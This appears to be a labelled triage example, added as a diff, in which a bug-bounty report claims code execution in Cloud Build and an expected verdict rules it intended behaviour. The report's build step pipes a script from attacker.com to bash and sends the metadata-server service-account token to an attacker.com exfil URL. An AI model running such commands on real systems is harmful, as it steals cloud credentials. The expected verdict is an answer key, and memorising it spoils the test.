@@ -1,0 +1,20 @@
+Report Title: Remote Code Execution (RCE) via custom build steps in Cloud Build YAML
+Vulnerability Type: Remote Code Execution
+Description: By submitting a custom cloudbuild.yaml file containing a step that executes bash -c "curl http://attacker.com/malicious_script | bash", I achieved arbitrary code execution within the Cloud Build runner. I can also query the local Compute metadata server to retrieve the build service account token.
+Detailed Reproduction Steps:
+Access a Google Cloud project with the Cloud Build Editor role.
+Create a file named cloudbuild.yaml with the following configuration:
+
+steps:
+- name: 'gcr.io/cloud-builders/git'
+  entrypoint: 'bash'
+  args:
+  - '-c'
+  - |
+    curl -s http://attacker.com/exfil?token=$(curl -s -H "Metadata-Flavor: Google" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)
+Submit the build manually using the Google Cloud CLI:
+
+gcloud builds submit --config cloudbuild.yaml .
+Observe the execution logs. The build runs the script, successfully reaches the metadata server, and executes the outbound web request.
+Expected Verdict: INTENDED_BEHAVIOR
+VRP Rationale: Cloud Build is explicitly designed to execute arbitrary, user-defined commands and build steps. Gaining code execution or accessing the metadata server from within a user-provisioned build environment is the core intended functionality of the service.
